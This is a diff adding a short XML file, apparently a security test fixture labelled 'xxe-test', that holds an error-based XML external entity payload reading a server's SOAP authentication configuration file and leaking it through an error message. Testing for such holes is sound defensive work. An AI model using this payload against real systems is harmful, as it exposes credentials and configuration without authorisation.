@@ -1,0 +1,8 @@
+<?xml version="1.0"?>
+<!DOCTYPE root [
+  <!ENTITY % file SYSTEM "file:///opt/out/instance/server/default/data/config-store/sourceid-soap-auth.xml">
+  <!ENTITY % eval "<!ENTITY &#x25; error SYSTEM 'file:///NONEXISTENT_XXE_EXFIL/%file;'>">
+  %eval;
+  %error;
+]>
+<root>xxe-test</root>
